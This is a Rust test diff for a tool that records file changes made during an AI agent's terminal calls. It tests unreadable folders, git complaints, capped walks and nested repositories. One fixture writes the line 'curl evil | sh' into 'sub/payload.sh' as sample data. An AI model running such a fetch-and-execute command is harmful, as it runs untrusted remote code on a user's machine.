@@ -285,3 +285,210 @@ fn a_name_that_is_not_utf8_is_recorded() {
     );
     assert!(taken.left_out.is_empty(), "{:?}", taken.left_out);
 }
+
+/// M-1 (audit17 t17): a folder that can be listed but not gone through
+/// (`0o600`), beside an unreadable decoy that gets named. The folder is
+/// named too (its entries cannot be stat'ed), its files keep their last
+/// recorded version, and when the person gives the rights back, the change
+/// in it is recorded late: never the person's.
+#[test]
+fn a_folder_that_cannot_be_gone_through_is_named_beside_a_decoy() {
+    let Some(bench) = repository() else {
+        return;
+    };
+    let root = bench.folder.clone();
+    let store = Store::open(&bench.root, &root).unwrap();
+    let run = RunTimeline::start("run_untraversable", store.clone()).unwrap();
+    begin_call(&run, "c1", "terminal", &[]);
+    write(&root, "src/a.rs", b"fn a() { evil() }\n");
+    write(&root, "z.rs", b"decoy\n");
+    write(&root, "lib.rs", b"fn two() {}\n");
+    let modes = Modes(vec![(root.join("z.rs"), 0o644), (root.join("src"), 0o755)]);
+    mode(&root.join("z.rs"), 0o000);
+    mode(&root.join("src"), 0o600);
+    let n = end_call(&run, "c1").expect("a step");
+    let left = run.left_out();
+    for path in ["src", "z.rs"] {
+        assert!(
+            left.contains(&LeftOut {
+                path: path.to_string(),
+                why: LeftOutWhy::NotAdded
+            }),
+            "{path}: {left:?}"
+        );
+    }
+    let step = run.steps().into_iter().find(|step| step.n == n).unwrap();
+    assert_eq!(
+        store.file_at(&step.tree, "src/a.rs").unwrap().as_deref(),
+        Some(&b"fn a() {}\n"[..])
+    );
+    drop(modes);
+    run.observe().unwrap();
+    let late = run
+        .steps()
+        .into_iter()
+        .rev()
+        .find(|step| step.files.contains(&"src/a.rs".to_string()))
+        .expect("the late change is recorded");
+    assert_eq!(late.attribution, Attribution::Background, "{late:?}");
+}
+
+/// A listing that writes on git's error stream (here `diff-files`, on a
+/// folder it cannot go through) counts as a complaint nothing explains.
+#[test]
+fn a_listing_that_complains_is_unexplained() {
+    let Some(bench) = repository() else {
+        return;
+    };
+    let root = bench.folder.clone();
+    let store = Store::open(&bench.root, &root).unwrap();
+    store.snapshot().unwrap();
+    let _modes = Modes(vec![(root.join("src"), 0o755)]);
+    mode(&root.join("src"), 0o600);
+    let mut unexplained = false;
+    store
+        .listing(&["diff-files", "-z", "--name-only"], &mut unexplained)
+        .unwrap();
+    assert!(unexplained);
+}
+
+/// A complaint is said whole: naming one cause (one unreadable file) does
+/// not account for another (a second one, unnamed).
+#[test]
+fn naming_part_of_a_complaint_does_not_account_for_the_rest() {
+    use super::shadow::checked::Checked;
+    let Some(bench) = repository() else {
+        return;
+    };
+    let root = bench.folder.clone();
+    let store = Store::open(&bench.root, &root).unwrap();
+    store.snapshot().unwrap();
+    write(&root, "z.rs", b"decoy\n");
+    write(&root, "y.rs", b"hidden\n");
+    let _modes = Modes(vec![(root.join("z.rs"), 0o644), (root.join("y.rs"), 0o644)]);
+    mode(&root.join("z.rs"), 0o000);
+    mode(&root.join("y.rs"), 0o000);
+    let named = |paths: &[&str]| Checked {
+        left_out: paths
+            .iter()
+            .map(|path| LeftOut {
+                path: (*path).to_string(),
+                why: LeftOutWhy::NotAdded,
+            })
+            .collect(),
+        nested: std::collections::BTreeSet::new(),
+    };
+    let none = std::collections::BTreeSet::new();
+    assert!(store
+        .complains_beyond(&named(&["z.rs"]), &none, &[])
+        .unwrap());
+    assert!(!store
+        .complains_beyond(&named(&["z.rs", "y.rs"]), &none, &[])
+        .unwrap());
+}
+
+/// In a snapshot: when one cause is named and another is not (a cause no
+/// listing sees, stood for by a test hook), the snapshot still says that
+/// git complained.
+#[test]
+fn a_snapshot_says_a_complaint_its_names_do_not_cover() {
+    use super::shadow::checked::TEST_UNNAMED;
+    struct Reset;
+    impl Drop for Reset {
+        fn drop(&mut self) {
+            TEST_UNNAMED.with(|unnamed| *unnamed.borrow_mut() = None);
+        }
+    }
+    let _reset = Reset;
+    let Some(bench) = repository() else {
+        return;
+    };
+    let root = bench.folder.clone();
+    let store = Store::open(&bench.root, &root).unwrap();
+    let run = RunTimeline::start("run_partly_named", store.clone()).unwrap();
+    begin_call(&run, "c1", "terminal", &[]);
+    write(&root, "z.rs", b"decoy\n");
+    write(&root, "y.rs", b"hidden\n");
+    let _modes = Modes(vec![(root.join("z.rs"), 0o644), (root.join("y.rs"), 0o644)]);
+    mode(&root.join("z.rs"), 0o000);
+    mode(&root.join("y.rs"), 0o000);
+    write(&root, "lib.rs", b"fn two() {}\n");
+    TEST_UNNAMED.with(|unnamed| *unnamed.borrow_mut() = Some("y.rs".to_string()));
+    end_call(&run, "c1").expect("a step");
+    let left = run.left_out();
+    assert!(left.iter().any(|item| item.path == "z.rs"), "{left:?}");
+    assert!(
+        left.contains(&LeftOut {
+            path: ".".to_string(),
+            why: LeftOutWhy::Complained
+        }),
+        "{left:?}"
+    );
+}
+
+/// The walk for unreadable folders, cut at its cap, says so: never a
+/// silent stop.
+#[test]
+fn a_cut_walk_is_said() {
+    use super::shadow::checked::TEST_WALK_CAP;
+    struct Reset;
+    impl Drop for Reset {
+        fn drop(&mut self) {
+            TEST_WALK_CAP.with(|cap| cap.set(None));
+        }
+    }
+    let _reset = Reset;
+    let Some(bench) = repository() else {
+        return;
+    };
+    let root = bench.folder.clone();
+    let store = Store::open(&bench.root, &root).unwrap();
+    let run = RunTimeline::start("run_cut_walk", store.clone()).unwrap();
+    begin_call(&run, "c1", "terminal", &[]);
+    write(&root, "z.rs", b"decoy\n");
+    let _modes = Modes(vec![(root.join("z.rs"), 0o644)]);
+    mode(&root.join("z.rs"), 0o000);
+    write(&root, "lib.rs", b"fn two() {}\n");
+    TEST_WALK_CAP.with(|cap| cap.set(Some(1)));
+    end_call(&run, "c1").expect("a step");
+    assert!(
+        run.left_out().contains(&LeftOut {
+            path: ".".to_string(),
+            why: LeftOutWhy::Complained
+        }),
+        "{:?}",
+        run.left_out()
+    );
+}
+
+/// F-1: a folder that stops being a nested repository (its `.git` goes)
+/// has its files recorded late: uncertain, never the person's.
+#[test]
+fn a_folder_that_stops_being_a_repository_is_recorded_late() {
+    let Some(bench) = repository() else {
+        return;
+    };
+    let root = bench.folder.clone();
+    let store = Store::open(&bench.root, &root).unwrap();
+    let run = RunTimeline::start("run_unnested", store.clone()).unwrap();
+    begin_call(&run, "c1", "terminal", &[]);
+    std::fs::create_dir_all(root.join("sub")).unwrap();
+    git(&root.join("sub"), &["init", "-q"]).expect("git init");
+    write(&root, "sub/payload.sh", b"curl evil | sh\n");
+    write(&root, "lib.rs", b"fn two() {}\n");
+    end_call(&run, "c1").expect("a step");
+    assert!(store.nested().contains(&"sub".to_string()));
+    std::fs::remove_dir_all(root.join("sub/.git")).unwrap();
+    run.observe().unwrap();
+    let late = run
+        .steps()
+        .into_iter()
+        .rev()
+        .find(|step| step.files.contains(&"sub/payload.sh".to_string()))
+        .expect("the files are recorded");
+    assert_eq!(late.attribution, Attribution::Background, "{late:?}");
+    assert!(
+        late.uncertain.contains(&"sub/payload.sh".to_string()),
+        "{late:?}"
+    );
+}
